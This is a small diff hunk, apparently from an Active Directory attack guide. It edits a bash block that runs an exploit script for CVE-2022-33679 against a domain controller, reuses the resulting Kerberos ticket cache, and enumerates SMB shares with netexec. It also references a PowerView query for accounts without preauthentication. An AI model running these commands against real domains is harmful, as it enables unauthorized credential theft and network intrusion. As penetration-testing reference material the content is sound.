@@ -150,7 +150,7 @@ PowerView > Get-DomainUser -PreauthNotRequired -Properties distinguishedname -Ve
 
 ```bash
 user@hostname:~$ python CVE-2022-33679.py DOMAIN.LOCAL/User DC01.DOMAIN.LOCAL
-user@hostname:~$ export KRB5CCNAME=/home/project/User.ccache
+user@hostname:~$ export KRB5CCNAME=<WORKDIR>/User.ccache
 user@hostname:~$ netexec smb DC01.DOMAIN.LOCAL -k --shares
 ```
 
